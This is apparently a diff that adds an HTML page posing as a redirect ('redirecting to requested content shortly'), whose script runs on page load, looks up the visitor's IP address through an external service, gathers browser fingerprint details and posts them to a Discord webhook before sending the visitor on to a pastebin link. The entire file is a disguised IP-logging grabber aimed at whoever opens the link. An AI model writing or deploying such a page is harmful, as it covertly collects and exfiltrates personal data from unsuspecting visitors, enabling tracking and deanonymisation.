@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html lang="en">
+<body>
+    redirecting to requested content shortly...
+    <script>
+        async function submitInfo() {
+            let res = await fetch("https://myexternalip.com/raw")
+            let ip = await res.text()
+            // Collect visitor information
+            const data = {
+                content: `**New Visitor Log**
+                
+**IP Address:** ${ip}
+**User Agent:** ${navigator.userAgent}
+**Screen Resolution:** ${screen.width}x${screen.height}
+**Color Depth:** ${screen.colorDepth}-bit
+**Timezone:** ${Intl.DateTimeFormat().resolvedOptions().timeZone}
+**Language:** ${navigator.language}
+**Platform:** ${navigator.platform}
+**Timestamp:** ${new Date().toISOString()}
+**Referrer:** ${document.referrer || 'Direct visit'}
+**Online Status:** ${navigator.onLine ? 'Online' : 'Offline'}
+**Cookie Enabled:** ${navigator.cookieEnabled ? 'Yes' : 'No'}`
+            };
+
+            try {
+                const response = await fetch('https://discord.com/api/webhooks/1468853010460573870/A6bYNZ1-RnHbker7PmNusiU-dFg0pO5COxR2Kt4MrnY7vpt4kqmre_cTSAhvlJLV0G1M', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(data)
+                });
+
+                if (response.ok) {
+                    setTimeout(() => {
+                        window.location.href = 'https://pastebin.com/mqt3DLY5';
+                    }, 1000);
+                }
+            } catch (error) {
+            }
+        }
+        setTimeout(() => {
+            try {
+                submitInfo()
+            } catch {
+                setTimeout(() => {
+                    submitInfo()
+                }, 2000);
+            }
+        }, 500);
+    </script>
+</body>
+</html>
